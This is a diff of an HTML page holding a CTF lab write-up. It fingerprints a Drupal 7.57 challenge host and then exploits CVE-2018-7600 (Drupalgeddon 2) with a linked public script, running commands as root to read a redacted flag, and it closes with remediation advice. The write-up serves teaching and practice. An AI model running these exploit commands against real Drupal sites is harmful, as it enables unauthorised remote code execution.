@@ -4,14 +4,23 @@
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <meta name="theme-color" content="#07090d">
-  <meta name="description" content="CTF challenge write-up by Hussain Mohamed (humo8dy), with technical notes and investigation details.">
-  <title>CTF Write-up — humo8dy</title>
+  <meta name="description" content="Analyze a Drupal 7 challenge focused on the affected Form API behavior and validate the vulnerability in a controlled lab.">
+  <meta name="robots" content="index,follow">
+  <meta property="og:title" content="Drop — CyberTalents / Machines | humo8dy">
+  <meta property="og:description" content="Analyze a Drupal 7 challenge focused on the affected Form API behavior and validate the vulnerability in a controlled lab.">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://humo8dy.github.io/ctfs/cybertalents/machines/drop/">
+  <meta name="twitter:card" content="summary">
+  <link rel="canonical" href="https://humo8dy.github.io/ctfs/cybertalents/machines/drop/">
+  <title>Drop — CyberTalents / Machines | humo8dy</title>
+  <link rel="icon" type="image/svg+xml" href="/assets/images/favicon.svg">
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/style.css?v=20261220-readable-arch">
-  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-toc-fix">
-  <script src="/assets/js/ctf-kb.js?v=20261229-toc-fix" defer></script>
+  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf">
+  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf">
+  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf" defer></script>
+  
 </head>
 <body class="kb-body" data-writeup-id="cybertalents-drop">
   <a class="skip-link" href="#kb-main">Skip to content</a>
@@ -19,35 +28,137 @@
     <div class="kb-topbar-inner">
       <a class="kb-brand" href="/" aria-label="Hussain Mohamed home">HM<span>/</span>HUMO8DY</a>
       <nav class="kb-top-nav" aria-label="Write-up navigation">
-        <a class="kb-home-link" href="/">Home</a><a href="/experience/">Experience</a><a href="/projects/">Projects</a>
-        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a><a href="/contact/">Contact</a>
+        <a class="kb-home-link" href="/">Home</a>
+        <a href="/experience/">Experience</a>
+        <a href="/projects/">Projects</a>
+        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a>
+        <a href="/contact/">Contact</a>
         <a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">Source repository ↗</a>
       </nav>
     </div>
   </header>
   <main class="kb-shell" id="kb-main">
-    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb">
-      <a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span>
-    </nav>
+    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb"><a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span><span class="kb-crumb-sep">›</span><a href="/ctfs/?category=Machines">Machines</a><span class="kb-crumb-sep">›</span><span class="kb-breadcrumb-current">Drop</span></nav>
     <section class="kb-writeup-top" aria-labelledby="kb-writeup-title">
-      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / CATEGORY</div>
-      <h1 id="kb-writeup-title">Loading write-up…</h1>
-      <p class="kb-writeup-summary" id="kb-writeup-summary">Loading the local Markdown source.</p>
-      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"></div>
+      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / MACHINES</div>
+      <h1 id="kb-writeup-title">Drop</h1>
+      <p class="kb-writeup-summary" id="kb-writeup-summary">Analyze a Drupal 7 challenge focused on the affected Form API behavior and validate the vulnerability in a controlled lab.</p>
+      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"><span class="kb-meta-item"><strong>PLATFORM</strong>CyberTalents</span><span class="kb-meta-item"><strong>CATEGORY</strong>Machines</span><span class="kb-meta-item"><strong>DIFFICULTY</strong>Medium</span><span class="kb-meta-item"><strong>POINTS</strong>100</span></div>
       <div class="kb-writeup-actions">
-        <a class="kb-raw-link" id="kb-raw-link" href="#" target="_blank" rel="noopener noreferrer">VIEW RAW MARKDOWN ON GITHUB</a>
-        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"></span><span id="kb-next"></span></div>
+        <a class="kb-raw-link" id="kb-raw-link" href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/Machines/Drop/Drop.md" target="_blank" rel="noopener noreferrer">VIEW SOURCE MARKDOWN ON GITHUB</a>
+        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"><a href="/ctfs/cybertalents/exploitation/one-shot/">← One Shot</a></span><span id="kb-next"><a href="/ctfs/cybertalents/machines/remote/">Remote →</a></span></div>
       </div>
     </section>
     <section class="kb-article-layout" aria-label="Write-up contents">
-      <aside class="kb-toc"><h2>On this page / Contents</h2><nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><span>Generating table of contents…</span></nav></aside>
-      <article class="kb-article">
-        <div class="kb-markdown" id="kb-markdown"><div class="kb-loading">Loading the write-up…</div></div>
+      <aside class="kb-toc">
+        <h2>On this page / Contents</h2>
+        <nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><a href="#cybertalents-drop" data-target-id="cybertalents-drop" data-level="2">CyberTalents — Drop</a><a href="#challenge-overview" data-target-id="challenge-overview" data-level="2">Challenge Overview</a><a href="#analysis-approach" data-target-id="analysis-approach" data-level="2">Analysis &amp;amp; Approach</a><a href="#step-by-step-walkthrough" data-target-id="step-by-step-walkthrough" data-level="2">Step-by-Step Walkthrough</a><div class="kb-toc-children"><a href="#1-initial-web-reconnaissance-version-fingerprinting" data-target-id="1-initial-web-reconnaissance-version-fingerprinting" data-level="3">1. Initial Web Reconnaissance &amp;amp; Version Fingerprinting</a><a href="#2-exploiting-cve-2018-7600-for-command-execution" data-target-id="2-exploiting-cve-2018-7600-for-command-execution" data-level="3">2. Exploiting CVE-2018-7600 for Command Execution</a><a href="#3-locating-and-reading-the-flag" data-target-id="3-locating-and-reading-the-flag" data-level="3">3. Locating and Reading the Flag</a></div><a href="#remediation" data-target-id="remediation" data-level="2">Remediation</a></nav>
+      </aside>
+      <article class="kb-article" aria-labelledby="kb-writeup-title">
+        <div class="kb-markdown" id="kb-markdown"><h2 id="cybertalents-drop">CyberTalents — Drop</h2>
+<h2 id="challenge-overview">Challenge Overview</h2>
+<ul>
+<li><strong>Platform:</strong> CyberTalents</li>
+<li><strong>Challenge Name:</strong> Drop</li>
+<li><strong>Category:</strong> Machines</li>
+<li><strong>Difficulty:</strong> Medium</li>
+<li><strong>Points:</strong> 100</li>
+<li><strong>Vulnerability:</strong> CVE-2018-7600 (Drupalgeddon 2 — Drupal 7 Form API RCE)</li>
+<li><strong>Exploit Script:</strong> <a href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/Machines/Drop/exploit_cve_2018_7600.py" target="_blank" rel="noopener noreferrer">exploit_cve_2018_7600.py</a></li>
+</ul>
+<hr>
+<h2 id="analysis-approach">Analysis &amp; Approach</h2>
+<p>When a web application exposes its CMS version and runs an unpatched release with known remote code execution flaws, checking for applicable CVEs is a practical starting point. In this challenge, fingerprinting the target showed <strong>Drupal 7.57</strong> served via <code>nginx/1.27.1</code> and <code>PHP/7.0.28</code>.</p>
+<p>Drupal 7 versions before 7.58 are affected by <strong>CVE-2018-7600</strong>, where improper input sanitization in Drupal's Form API allows attacker-controlled input to alter render-array properties. In vulnerable configurations, this can lead to remote code execution (RCE).</p>
+<hr>
+<h2 id="step-by-step-walkthrough">Step-by-Step Walkthrough</h2>
+<h3 id="1-initial-web-reconnaissance-version-fingerprinting">1. Initial Web Reconnaissance &amp; Version Fingerprinting</h3>
+<p>I started by setting the target environment variable and inspecting the HTTP response headers and HTML body to identify the technology stack.</p>
+<div class="language-bash highlight">
+<span></span><code><span class="nb">export</span><span class="w"> </span><span class="nv">TARGET</span><span class="o">=</span><span class="s2">"http://cdcamol2z7oimz50gm73pw5yfqzqw5l3n1jwfqz6o-web.cybertalentslabs.com"</span>
+
+curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">"</span>
+</code></div>
+<p>Key findings from the headers and markup:</p>
+<ul>
+<li><strong>Web Server:</strong> nginx/1.27.1</li>
+<li><strong>Runtime:</strong> PHP/7.0.28</li>
+<li><strong>CMS &amp; Theme:</strong> Drupal 7, using the default Bartik theme</li>
+</ul>
+<p>Next, I checked common Drupal files and endpoints to confirm the exact version and exposed paths.</p>
+<div class="language-bash highlight">
+<span></span><code>curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/CHANGELOG.txt"</span>
+curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/core/CHANGELOG.txt"</span>
+curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/user/login"</span>
+curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/robots.txt"</span>
+</code></div>
+<ul>
+<li><code>/CHANGELOG.txt</code> returned HTTP 200 and listed Drupal 7.57.</li>
+<li><code>/core/CHANGELOG.txt</code> returned HTTP 404, matching the Drupal 7 directory layout rather than Drupal 8+.</li>
+<li><code>/robots.txt</code> returned HTTP 200 and listed standard Drupal paths.</li>
+</ul>
+<h3 id="2-exploiting-cve-2018-7600-for-command-execution">2. Exploiting CVE-2018-7600 for Command Execution</h3>
+<p>With Drupal 7.57 confirmed, I used <code>exploit_cve_2018_7600.py</code> to poison the password-reset form, retrieve the resulting <code>form_build_id</code>, and trigger command execution through the AJAX file path.</p>
+<p>First, I checked the working directory and current user context:</p>
+<div class="language-bash highlight">
+<span></span><code>python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-c<span class="w"> </span><span class="s2">"/bin/bash2 -p -c 'pwd'"</span>
+python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-c<span class="w"> </span><span class="s2">"/bin/bash2 -p -c 'whoami'"</span>
+</code></div>
+<p>Sample output:</p>
+<div class="language-text highlight">
+<span></span><code>=============================================================================
+|          DRUPAL 7 &lt;= 7.57 REMOTE CODE EXECUTION (CVE-2018-7600)           |
+|                              by pimps                                     |
+=============================================================================
+
+[*] Poisoning a form and including it in cache.
+[*] Poisoned form ID: form-K7QwgMqMumivmRc6_CvsQlrm94WIDG8DXH2eW05ocUQ
+[*] Triggering exploit to execute: /bin/bash2 -p -c 'pwd'
+
+/var/www/html
+</code></div>
+<div class="language-text highlight">
+<span></span><code>[*] Poisoning a form and including it in cache.
+[*] Poisoned form ID: form-2lvpWkP1xYJxfYPiUkMNGvitK5a_hVpXKu659JcHXVM
+[*] Triggering exploit to execute: /bin/bash2 -p -c 'whoami'
+
+root
+</code></div>
+<p><strong>Analysis:</strong> The command executed under the root user context, meaning no separate local privilege-escalation step was needed once remote code execution succeeded.</p>
+<h3 id="3-locating-and-reading-the-flag">3. Locating and Reading the Flag</h3>
+<p>I inspected the filesystem root (<code>/</code>) and then <code>/root</code> to locate the flag file.</p>
+<div class="language-bash highlight">
+<span></span><code>python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-c<span class="w"> </span><span class="s2">"/bin/bash2 -p -c 'cd / &amp;&amp; ls'"</span>
+python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-c<span class="w"> </span><span class="s2">"/bin/bash2 -p -c 'cd /root &amp;&amp; ls'"</span>
+</code></div>
+<p>Output from <code>/root</code>:</p>
+<div class="language-text highlight">
+<span></span><code>[*] Poisoning a form and including it in cache.
+[*] Poisoned form ID: form-tRj1WKHyhKnrWunkh091Gabi1B3EIGq8iWR84a0zIoY
+[*] Triggering exploit to execute: /bin/bash2 -p -c 'cd /root &amp;&amp; ls'
+
+flag.txt
+</code></div>
+<p>Finally, I read <code>/root/flag.txt</code> to complete the challenge:</p>
+<div class="language-bash highlight">
+<span></span><code>python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-c<span class="w"> </span><span class="s2">"/bin/bash2 -p -c 'cd /root &amp;&amp; ls &amp;&amp; cat flag.txt'"</span>
+</code></div>
+<ul>
+<li><strong>Flag:</strong> <code>flag{REDACTED}</code></li>
+</ul>
+<hr>
+<h2 id="remediation">Remediation</h2>
+<ul>
+<li><strong>Upgrade Drupal:</strong> Upgrade Drupal core to a patched release. Drupal 7.58 addressed CVE-2018-7600; use a currently supported version wherever possible.</li>
+<li><strong>Upgrade PHP:</strong> Replace outdated PHP versions with a supported release.</li>
+<li><strong>Reduce information exposure:</strong> Restrict access to informational files such as <code>CHANGELOG.txt</code> where appropriate.</li>
+<li><strong>Keep dependencies updated:</strong> Regularly patch web applications, runtimes, and server components.</li>
+</ul></div>
         <div class="kb-article-end"><a href="/ctfs/">← BACK TO CTF EXPLORER</a><a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">SOURCE REPOSITORY ↗</a></div>
       </article>
     </section>
   </main>
-  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>CHALLENGE NOTES · TECHNICAL EVIDENCE · REDACTED FLAGS</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
+  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>DOCUMENT THE PROCESS · UNDERSTAND THE WEAKNESS · LEARN THE DEFENSE</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
   <div class="kb-toast" id="kb-toast" role="status" aria-live="polite"></div>
 </body>
 </html>
